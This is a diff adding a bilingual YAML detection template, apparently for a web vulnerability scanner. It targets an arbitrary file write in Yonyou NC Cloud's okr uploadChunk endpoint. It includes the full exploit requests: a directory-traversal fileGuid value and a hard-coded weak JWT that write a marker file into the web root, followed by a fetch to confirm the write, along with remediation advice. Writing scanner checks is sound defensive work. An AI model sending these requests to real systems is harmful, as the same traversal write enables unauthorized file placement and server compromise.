@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-yonyou-okr-uploadchunk
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ncchr/pm/okr/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1
+    Headers: "Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9\naccessTokenNcc: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyaWQiOiIxIn0.F5qVK-ZZEgu3WjlzIANk2JXwF49K5cBruYMnIOxItOQ"
+    PostData: "--024ff46f71634a1c9bf8ec5820c26fa9\r\nContent-Disposition: form-data; name=\"file\"; filename=\".ts7381ys.txt\"\r\n\r\ntssysokr7381conv\r\n--024ff46f71634a1c9bf8ec5820c26fa9--\r\n"
+    AdditionalParams: ''
+    Remark: 'fileGuid 目录穿越将分片写到 nccloud Web 根，JWT 为公开的 userid=1 弱令牌'
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /nccloud/.ts7381ys.txt
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '回取写入文件验证落盘成功'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: tssysokr7381conv
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '8.8'
+Fingerprint: '用友'
+Lang: [java]
+Tags: [upload]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 NC Cloud okr uploadChunk 任意文件写入
+    Description: |
+      用友 NC Cloud /ncchr/pm/okr/attachment/uploadChunk 接口使用固定弱 JWT（userid=1）即可通过校验，fileGuid 参数未过滤目录穿越，分片文件可写到 nccloud Web 根目录。
+      判定依据：写入内容为固定标记 tssysokr7381conv 的 txt 文件并回读，响应包含该标记即证明写入成功（非仅凭 200）。
+      已知边界：以 txt 写入验证写入能力，未落地可直接解析的脚本；已修补 fileGuid 校验的版本不命中。
+    Solution: |
+      升级用友官方补丁；校验 fileGuid 白名单目录；作废弱 JWT 并强制强签名令牌。
+    AffectedProducts: 用友 NC Cloud
+  en:
+    Name: Yonyou NC Cloud okr uploadChunk Arbitrary File Write
+    Description: |
+      The /ncchr/pm/okr/attachment/uploadChunk endpoint of NC Cloud accepts a fixed weak JWT (userid=1); fileGuid lacks traversal validation so chunks can be written into the nccloud web root.
+      Detection: a txt file containing the fixed marker tssysokr7381conv is written and fetched back; the marker in the response proves the write (not status-code-only).
+      Limits: validates write capability via txt, not a directly parseable script; patched fileGuid validation does not match.
+    Solution: |
+      Apply Yonyou patch; whitelist fileGuid directories; revoke the weak JWT and require strong tokens.
+    AffectedProducts: Yonyou NC Cloud
